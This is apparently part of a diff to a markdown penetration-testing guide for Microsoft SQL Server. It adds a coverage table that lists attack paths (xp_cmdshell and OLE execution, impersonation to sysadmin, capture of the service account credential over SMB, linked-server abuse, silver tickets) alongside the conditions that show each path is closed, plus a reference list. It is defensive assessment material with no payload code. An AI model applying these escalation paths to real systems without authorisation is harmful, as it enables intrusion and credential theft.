@@ -464,3 +794,47 @@ The post-credential ladder is a staple of HTB/Proving-Grounds/OSCP-style AD boxe
 The 2026 SQL Server advisories are patch-gated memory-corruption bugs, not post-credential technique primitives: **CVE-2026-94511** (heap overflow, authenticated network RCE, SQL Server 2017–2025, November 2026 GDR) and **CVE-2026-96956** (stack overflow → SYSTEM elevation, October 2026) both require an existing authorized connection and a crafted payload — relevant only as a one-line "is the build patched?" check during S1 fingerprinting, confirmed against the MSRC Security Update Guide and the KB for the running build (`ProductVersion` from S1 maps to the patch level). They do not change the ladder above; the in-engine primitives are the durable craft.
 
 *Supplement added 2026-11-19 (claude-opus-4-8). Primitives verified against Microsoft Learn primary docs (sp_OACreate / OLE Automation Procedures, OPENROWSET BULK rowset provider, EXECUTE AS, linked servers & ad-hoc distributed queries, default trace / fn_trace_gettable, Always Encrypted & TDE key hierarchy) and xp_readerrorlog usage notes; 2026 MSRC advisories (CVE-2026-94511, CVE-2026-96956) spot-checked against vendor update guidance — treat MSRC as authoritative over aggregators. Focus per brief: TTPs for finding and proving weaknesses from a single SQL login; CVEs older than ~1 year carry at most one line of historical context.*
+
+---
+
+## Coverage closeout — falsifiable claims
+
+Frame coverage as claims you actively tried to *disprove*: a claim you attacked hard and could not break is evidence; a checklist you ticked is not. For each claim below, record the method, the payloads, the result — and the boundary you did not cross, so any residual-risk statement stays honest.
+
+| Claim you tried to prove | Rejected (secure) if |
+|---|---|
+| A non-sysadmin login can reach OS execution | xp_cmdshell, OLE, CLR, external script, and Agent paths all fail or are config-gated and you cannot enable them (Phases 4, S3–S4) |
+| An unprivileged login can escalate to sysadmin | No IMPERSONATE grants on sysadmin logins, no TRUSTWORTHY databases owned by sysadmin, no CONTROL SERVER / ALTER ANY LOGIN permissions (Phases 3, 5, S1–S2) |
+| The service account's credential can be captured | All UNC-touching procs blocked or no outbound SMB reaches your listener; DNS egress also fails (Phases 7, S8–S9) |
+| Linked servers extend trust to privileged remote logins | No linked servers exist, or all links map to least-privilege with rpc out disabled (Phase 6, S6) |
+| A silver ticket can forge access to the instance | The service account is a gMSA (128-byte random password defeats kerberoast); or no MSSQLSvc SPN is registered (Phase 8) |
+| Sensitive data is readable via file-read primitives | OPENROWSET BULK reads fail (no bulkadmin/ADMINISTER BULK OPERATIONS), or the service account's filesystem access is restricted to the data directories (S7) |
+| The engine reveals internal state to low-privilege logins | `@@version`, `sys.databases`, `sys.sql_logins`, error messages, and the ERRORLOG all require privileges the test login lacks (Phases 1, 3, S10) |
+| A web application's SQL injection reaches the full ladder | Stacked queries are blocked by the driver; UNION SELECT is the ceiling, and the backend login is not sysadmin (Phase 2b) |
+| Configuration changes persist after the engagement | Every `sp_configure` revert was executed, every created object (proc, table, assembly) was dropped, every temp file was deleted; the ERRORLOG/default trace confirms no orphaned events (S10) |
+
+The one claim you can rarely close from outside: **whether the SQL instance's TDS traffic is encrypted end-to-end or only to a TLS terminator.** `Encrypt=True` in the connection string forces TDS encryption, but a network-segment capture between the app tier and the instance is the only proof that plaintext T-SQL is not crossing the wire. Name it as a deployment requirement, not an application property.
+
+## References
+
+- Microsoft Learn — xp_cmdshell server configuration option: https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option
+- Microsoft Learn — xp_cmdshell (Transact-SQL): https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/xp-cmdshell-transact-sql
+- Microsoft Learn — EXECUTE AS (Transact-SQL): https://learn.microsoft.com/en-us/sql/t-sql/statements/execute-as-transact-sql
+- Microsoft Learn — Extending Database Impersonation by Using EXECUTE AS: https://learn.microsoft.com/en-us/sql/relational-databases/security/authentication-access/extending-database-impersonation-by-using-execute-as
+- Microsoft Learn — TRUSTWORTHY database property: https://learn.microsoft.com/en-us/sql/relational-databases/security/trustworthy-database-property
+- Microsoft Learn — Linked Servers (Database Engine): https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine
+- Microsoft Learn — OLE Automation Procedures server configuration option: https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/ole-automation-procedures-server-configuration-option
+- Microsoft Learn — sp_OACreate (Transact-SQL): https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/sp-oacreate-transact-sql
+- Microsoft Learn — OPENROWSET (Transact-SQL): https://learn.microsoft.com/en-us/sql/t-sql/functions/openrowset-transact-sql
+- Microsoft Learn — Always Encrypted: https://learn.microsoft.com/en-us/sql/relational-databases/security/encryption/always-encrypted-database-engine
+- Microsoft Learn — Transparent Data Encryption (TDE): https://learn.microsoft.com/en-us/sql/relational-databases/security/encryption/transparent-data-encryption
+- Microsoft Learn — RPC and RPC Out on a linked server (archived blog): https://learn.microsoft.com/en-us/archive/blogs/jason_howell/what-is-the-rpc-and-rpc-out-option-on-a-sql-server-linked-server
+- MSRC Security Update Guide — CVE-2026-94511 (SQL Server RCE, November 2026): https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-94511
+- MSRC Security Update Guide — CVE-2026-96956 (SQL Server elevation of privilege, October 2026): https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96956
+- MSRC Security Update Guide — CVE-2026-54118 (SQL Server RCE, Critical): https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-54118
+- MSRC Security Update Guide — CVE-2026-26116 (SQL Server EoP): https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26116
+- NetSPI — How to Hack Database Links in SQL Server: https://www.netspi.com/blog/technical-blog/network-pentesting/how-to-hack-database-links-in-sql-server/
+- NetSPI — Hacking SQL Server Stored Procedures Part 1: (un)Trustworthy Databases: https://www.netspi.com/blog/technical-blog/network-penetration-testing/hacking-sql-server-stored-procedures-part-1-untrustworthy-databases/
+- IBM X-Force — Databases Beware: Abusing Microsoft SQL Server with SQLRecon: https://www.ibm.com/think/x-force/databases-beware-abusing-microsoft-sql-server-with-sqlrecon
+- Redgate Simple Talk — How to Close SQL Server Operational Blind Spots (Linked Servers, DMVs, and KILL Command Security Risks): https://www.red-gate.com/simple-talk/databases/sql-server/how-to-close-sql-server-operational-blind-spots-linked-servers-dmvs-and-kill-command-security-risks-fixes/
+- impacket mssqlclient.py source (flags: -windows-auth, -k, -port, -db, -hashes, -command): https://github.com/fortra/impacket
